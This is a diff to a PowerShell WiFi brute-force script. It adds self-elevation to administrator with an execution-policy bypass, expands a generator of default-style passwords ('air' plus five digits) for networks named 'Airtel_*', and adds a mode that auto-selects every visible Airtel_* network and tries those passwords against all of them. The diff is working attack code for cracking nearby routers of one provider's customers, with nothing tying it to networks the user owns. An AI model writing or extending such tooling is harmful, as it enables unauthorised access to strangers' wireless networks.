@@ -1,7 +1,29 @@
-# Brute-Force WiFi - Password Testing Tool
+﻿# Brute-Force WiFi - Password Testing Tool
 # Version 1.0
 # Tested on: Windows 10 LTSC
 # Requires: Windows, PowerShell, Admin Rights, Wireless Adapter
+
+# Self-elevate to Administrator if not already running elevated
+$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+if (-not $isAdmin) {
+    if ($PSCommandPath) {
+        Write-Host "Requesting administrator privileges..." -ForegroundColor Yellow
+        Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" -Verb RunAs
+        exit
+    }
+    else {
+        Write-Warning "Please run PowerShell as Administrator."
+        return
+    }
+}
+
+try {
+    Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force -ErrorAction SilentlyContinue
+} catch {}
+
+if ($PSScriptRoot) {
+    Set-Location -Path $PSScriptRoot
+}
 
 # Script Configuration
 $CONFIG = @{
@@ -908,26 +930,34 @@ function Generate-AirtelPatternPasswords {
     param([string]$SSID)
 
     # If the network name starts with "Airtel_" (e.g. "Airtel_34F2"), generate
-    # passwords of the form air***** where each * is a DIFFERENT digit:
-    #   10P5 = 10*9*8*7*6 = 30,240 candidates (air01234, air01235, ... air98765)
+    # passwords of the form air*****:
+    #   1) 10P5 = 30,240 distinct-digit candidates first (air01234 .. air98765)
+    #   2) remaining 69,760 repeated-digit candidates (air00000 .. air99999)
     if ($SSID -notmatch '(?i)^airtel_') { return @() }
 
-    $results = [System.Collections.Generic.List[string]]::new()
+    $results = [System.Collections.Generic.List[string]]::new(100000)
+    $repeated = [System.Collections.Generic.List[string]]::new(69760)
     for ($a = 0; $a -le 9; $a++) {
         for ($b = 0; $b -le 9; $b++) {
-            if ($b -eq $a) { continue }
             for ($c = 0; $c -le 9; $c++) {
-                if ($c -eq $a -or $c -eq $b) { continue }
                 for ($d = 0; $d -le 9; $d++) {
-                    if ($d -eq $a -or $d -eq $b -or $d -eq $c) { continue }
                     for ($e = 0; $e -le 9; $e++) {
-                        if ($e -eq $a -or $e -eq $b -or $e -eq $c -or $e -eq $d) { continue }
-                        [void]$results.Add("air$a$b$c$d$e")
+                        $pw = "air$a$b$c$d$e"
+                        if ($b -ne $a -and
+                            $c -ne $a -and $c -ne $b -and
+                            $d -ne $a -and $d -ne $b -and $d -ne $c -and
+                            $e -ne $a -and $e -ne $b -and $e -ne $c -and $e -ne $d) {
+                            [void]$results.Add($pw)
+                        }
+                        else {
+                            [void]$repeated.Add($pw)
+                        }
                     }
                 }
             }
         }
     }
+    $results.AddRange($repeated)
     return $results
 }
 
@@ -1182,10 +1212,36 @@ function Start-WifiCrack {
             Write-Host ("    Signal: {0}% | Security: {1}" -f $networks[$i].Signal, $security) -ForegroundColor Gray
         }
 
+        # Mode selection: Airtel Mode (auto-select all Airtel_* networks) or Advanced Mode (manual selection)
+        $mode = $null
+        do {
+            Write-Host "`nSelect Mode:" -ForegroundColor Cyan
+            Write-Host "[1] Airtel Mode   - Auto-select all visible Airtel_* networks and test them together" -ForegroundColor Green
+            Write-Host "[2] Advanced Mode - Manually select which networks to test" -ForegroundColor Yellow
+            $modeInput = (Read-Host "Enter mode (1 or 2)").Trim()
+            if ($modeInput -in @('1', 'airtel', 'Airtel')) { $mode = 'Airtel'; break }
+            if ($modeInput -in @('2', 'advanced', 'Advanced')) { $mode = 'Advanced'; break }
+            Write-Host "Invalid selection. Enter 1 for Airtel Mode or 2 for Advanced Mode." -ForegroundColor Red
+        } while ($true)
+
         # Multi-network selection with validation
         # The same password list is tried against every selected network on each pass
         $validIndices = 0..($networks.Count - 1)
         $selectedIndices = @()
+        if ($mode -eq 'Airtel') {
+            $selectedIndices = @(for ($i = 0; $i -lt $networks.Count; $i++) {
+                if ($networks[$i].SSID -match '(?i)^airtel_') { $i }
+            })
+            if ($selectedIndices.Count -eq 0) {
+                Write-Host "`nNo Airtel_* networks found. Switching to Advanced Mode for manual selection." -ForegroundColor Yellow
+                $mode = 'Advanced'
+            }
+            else {
+                Write-Host "`nAirtel Mode: Auto-selected $($selectedIndices.Count) Airtel_* network(s)." -ForegroundColor Green
+            }
+        }
+
+        if ($mode -eq 'Advanced') {
         do {
             try {
                 $selection = Read-Host "`nEnter network numbers to test (e.g. 0,2,3 or 0-2; range 0-$($networks.Count - 1))"
@@ -1220,6 +1276,7 @@ function Start-WifiCrack {
                 Write-Host "Invalid input. Please enter numbers separated by commas (e.g. 0,2,3)." -ForegroundColor Red
             }
         } while ($true)
+        }
 
         $targets = foreach ($idx in $selectedIndices) {
             $net = $networks[$idx]
